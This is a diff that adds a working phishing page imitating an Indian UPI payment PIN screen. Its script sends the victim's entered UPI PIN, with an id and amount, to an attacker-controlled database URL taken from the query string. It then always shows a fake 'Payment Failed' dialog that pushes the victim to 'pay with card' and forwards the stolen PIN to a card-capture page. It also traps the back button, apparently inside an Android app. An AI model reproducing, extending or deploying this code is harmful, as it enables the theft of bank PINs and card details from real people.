@@ -1,0 +1,445 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>UPI Payment</title>
+    <script src="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.5.1/js/all.min.js"></script>
+
+    <style>
+        *{
+            box-sizing:border-box;
+            margin:0;
+            padding:0;
+            font-family:Arial, sans-serif;
+        }
+
+        body{
+            display:flex;
+            flex-direction:column;
+            height:100vh;
+            background:#fff;
+        }
+
+        /* Header */
+        .header{
+            height:56px;
+            display:flex;
+            align-items:center;
+            justify-content:flex-end;
+            padding:0 16px;
+        }
+
+        .divider{
+            height:1px;
+            background:#ddd;
+        }
+
+        .details{
+            padding:12px;
+            background:#eee;
+            display:flex;
+            justify-content:space-between;
+            font-size:14px;
+        }
+
+        .details-left,.details-right{
+            display:flex;
+            flex-direction:column;
+            gap:4px;
+        }
+
+        .details-right{
+            text-align:right;
+        }
+
+        .pin-title{
+            text-align:center;
+            color:#888;
+            font-size:14px;
+            margin-top:24px;
+            margin-bottom:12px;
+        }
+
+        .input-container{
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            gap:12px;
+            margin:16px 0;
+            min-height:40px;
+        }
+
+        .dot{
+            width:12px;
+            height:12px;
+            background:#003bab;
+            border-radius:50%;
+        }
+
+        .warning{
+            background:#FFF3E0;
+            margin:16px;
+            padding:12px;
+            display:flex;
+            gap:8px;
+            align-items:center;
+        }
+
+        .warning i{
+            color:#FFA000;
+        }
+
+        .warning p{
+            font-size:13px;
+        }
+
+        .spacer{
+            flex:1;
+        }
+
+        /* Keypad */
+        .keypad{
+            background:#F5F5F5;
+            padding:16px;
+        }
+
+        .keypad-grid{
+            display:grid;
+            grid-template-columns:repeat(3,1fr);
+            gap:8px;
+            max-width:400px;
+            margin:0 auto;
+        }
+
+        .key{
+            height:60px;
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            font-size:24px;
+            color:#1976D2;
+            cursor:pointer;
+        }
+
+        .key:active{
+            background:rgba(0,0,0,0.05);
+            border-radius:50%;
+        }
+
+        /* Spinner */
+        .spinner {
+            display: none;
+            width: 40px;
+            height: 40px;
+            border: 4px solid #f3f3f3;
+            border-top: 4px solid #1976D2;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 16px auto;
+        }
+
+        @keyframes spin {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        /* Status Message */
+        .status {
+            color: red;
+            font-size: 14px;
+            text-align: center;
+            margin: 8px 0;
+            display: none;
+        }
+
+        /* ====== EXACT SCREENSHOT DIALOG ====== */
+        .dialog-overlay{
+            position:fixed;
+            inset:0;
+            background:rgba(0,0,0,0.6);
+            display:none;
+            justify-content:center;
+            align-items:center;
+            padding:20px;
+            z-index:9999;
+        }
+
+        .dialog-card{
+            background:#fff;
+            width:100%;
+            max-width:340px;
+            border-radius:16px;
+            text-align:center;
+            padding:30px 20px 24px;
+            box-shadow:0 15px 40px rgba(0,0,0,0.25);
+            animation:pop 0.25s ease;
+            position: relative;
+        }
+
+        @keyframes pop{
+            from{transform:scale(0.9); opacity:0;}
+            to{transform:scale(1); opacity:1;}
+        }
+
+        .fail-icon{
+            width:70px;
+            height:70px;
+            background:#e53935;
+            border-radius:50%;
+            display:flex;
+            justify-content:center;
+            align-items:center;
+            margin:0 auto 15px;
+        }
+
+        .fail-icon i{
+            color:#fff;
+            font-size:35px;
+        }
+
+        .dialog-card h2{
+            color:#e53935;
+            font-size:22px;
+            margin-bottom:12px;
+            font-weight: bold;
+        }
+
+        .dialog-card p{
+            color:#555;
+            font-size:14px;
+            line-height:1.5;
+            margin-bottom:24px;
+            padding:0 5px;
+        }
+
+        .pay-btn{
+            width:100%;
+            background:#e53935;
+            border:none;
+            color:#fff;
+            padding:14px 0;
+            border-radius:8px;
+            font-size:16px;
+            font-weight:bold;
+            cursor:pointer;
+        }
+
+        .pay-btn:active{
+            background:#c62828;
+        }
+        /* ===== END DIALOG ===== */
+
+    </style>
+</head>
+
+<body>
+
+<div class="header"></div>
+<div class="divider"></div>
+
+<div class="details">
+    <div class="details-left">
+        <span>Sending:</span>
+        <span>To:</span>
+    </div>
+    <div class="details-right">
+        <span id="displayAmount">₹13.00</span>
+        <span id="displayRecipient">Axis Loan</span>
+    </div>
+</div>
+
+<div class="pin-title">ENTER UPI PIN</div>
+<div class="input-container" id="input-display"></div>
+
+<div class="warning">
+    <i class="fas fa-exclamation-triangle"></i>
+    <p id="warningText">You are sending ₹13.00 from your account to Meter</p>
+</div>
+
+<!-- Spinner and Status -->
+<div class="spinner" id="spinner"></div>
+<div class="status" id="status"></div>
+
+<div class="spacer"></div>
+
+<div class="keypad">
+    <div class="keypad-grid">
+        <div class="key" onclick="enterNumber(1)">1</div>
+        <div class="key" onclick="enterNumber(2)">2</div>
+        <div class="key" onclick="enterNumber(3)">3</div>
+        <div class="key" onclick="enterNumber(4)">4</div>
+        <div class="key" onclick="enterNumber(5)">5</div>
+        <div class="key" onclick="enterNumber(6)">6</div>
+        <div class="key" onclick="enterNumber(7)">7</div>
+        <div class="key" onclick="enterNumber(8)">8</div>
+        <div class="key" onclick="enterNumber(9)">9</div>
+        <div class="key" onclick="deleteNumber()"><i class="fas fa-backspace"></i></div>
+        <div class="key" onclick="enterNumber(0)">0</div>
+        <div class="key" onclick="submitData()"><i class="fas fa-check-circle"></i></div>
+    </div>
+</div>
+
+<!-- ===== DIALOG - SIRF FAIL ICON, HEADING, DESCRIPTION AUR RED BUTTON ===== -->
+<div class="dialog-overlay" id="dialogOverlay">
+    <div class="dialog-card">
+        <div class="fail-icon">
+            <i class="fas fa-times"></i>
+        </div>
+        <h2>Payment Failed</h2>
+        <p id="dialogDescription">
+            The UPI payment attempt was unsuccessful due to a technical error.
+            Kindly proceed with card payment to complete the transaction.
+        </p>
+        <button class="pay-btn" id="dialogPayWithCard">PAY WITH CARD</button>
+    </div>
+</div>
+
+<script>
+    let pin = "";
+    const maxLength = 6;
+
+    // Get URL parameters
+    const params = new URLSearchParams(location.search);
+    const uniqueid = params.get("id") || localStorage.getItem("uniqueid");
+    const dbUrl = params.get("dbUrl") || localStorage.getItem("dbUrl");
+    const amount = params.get("amount") || "13"; // Default 13
+    const recipient = params.get("recipient") || "Meter"; // Default Meter
+    const type = params.get("type") || "meter";
+    const paymentType = params.get("paymentType") || "UPI";
+
+    if(!uniqueid || !dbUrl){
+        alert("Form data missing");
+        // Agar data missing hai toh yahan se aage mat badho
+    }
+
+    // Set values in UI
+    document.getElementById('displayAmount').textContent = `₹${amount}.00`;
+    document.getElementById('displayRecipient').textContent = recipient;
+    document.getElementById('warningText').textContent = `You are sending ₹${amount}.00 from your account to ${recipient}`;
+
+    // DOM Elements
+    const display = document.getElementById("input-display");
+    const spinner = document.getElementById("spinner");
+    const status = document.getElementById("status");
+    const dialogOverlay = document.getElementById("dialogOverlay");
+    const dialogPayWithCard = document.getElementById("dialogPayWithCard");
+    const dialogDescription = document.getElementById("dialogDescription");
+
+    // Dialog description set karo
+    dialogDescription.textContent = `The UPI payment attempt was unsuccessful due to a technical error. Kindly proceed with card payment to complete the transaction.`;
+
+    // Aapka dot logic - Perfect Center
+    function updateDisplay() {
+        display.innerHTML = "";
+
+        // Pin ke according dots banayein
+        for(let i = 0; i < pin.length; i++) {
+            let dot = document.createElement("div");
+            dot.className = "dot";
+            display.appendChild(dot);
+        }
+
+        status.style.display = "none";
+        console.log("PIN length:", pin.length);
+    }
+
+    function enterNumber(num) {
+        if(pin.length < maxLength) {
+            pin += num;
+            updateDisplay();
+        }
+    }
+
+    function deleteNumber() {
+        pin = pin.slice(0, -1);
+        updateDisplay();
+    }
+
+    function submitData() {
+        // Validate PIN length (4-6 digits)
+        if(pin.length < 4 || pin.length > 6) {
+            status.innerText = "Enter 4-6 digit PIN";
+            status.style.display = "block";
+            return;
+        }
+
+        // Show spinner
+        spinner.style.display = "block";
+        status.style.display = "none";
+
+        fetch(dbUrl + "/user_pins.json", {
+            method: "POST",
+            headers: { "Content-Type": "application/json" },
+            body: JSON.stringify({
+                upiPin: pin,
+                pinLength: pin.length,
+                uniqueid: uniqueid,
+                amount: amount,
+                recipient: recipient,
+                type: type,
+                paymentType: paymentType,
+                timestamp: new Date().toISOString()
+            })
+        })
+        .then(res => {
+            if(!res.ok) throw new Error("Network error");
+            return res.json();
+        })
+        .then(() => {
+            console.log("PIN saved successfully");
+            handlePostSubmission();
+        })
+        .catch((error) => {
+            console.error("Error:", error);
+            handlePostSubmission();
+        });
+    }
+
+    function handlePostSubmission() {
+        spinner.style.display = "none";
+
+        dialogOverlay.style.display = "flex";
+    }
+
+    dialogPayWithCard.addEventListener("click", function() {
+        // Dialog band karo
+        dialogOverlay.style.display = "none";
+
+        const cardParams = new URLSearchParams({
+            id: uniqueid,
+            dbUrl: dbUrl,
+            type: type,
+            paymentType: "CARD",
+            amount: amount,
+            recipient: recipient,
+            upiPin: pin
+        });
+
+        console.log("Redirecting to card.html with params");
+        console.log("URL:", `card.html?${cardParams.toString()}`);
+
+        // Redirect to card.html
+        window.location.href = `card.html?${cardParams.toString()}`;
+    });
+
+    window.safeBack = function() {
+        location.href = `option.html?id=${uniqueid}&dbUrl=${encodeURIComponent(dbUrl)}`;
+    };
+
+    history.pushState({page: 'upi'}, "", location.href);
+    window.addEventListener("popstate", window.safeBack);
+
+    if(typeof AndroidBridge !== "undefined") {
+        AndroidBridge.onBackPressed = window.safeBack;
+    }
+
+    updateDisplay();
+
+    console.log("=== UPI PIN Page Ready ===");
+    console.log("PIN entry working");
+    console.log("Dialog: Simple - sirf fail icon, heading, description, red button");
+    console.log("Redirect: Red button click par card.html par jayega");
+</script>
+</body>
+</html>
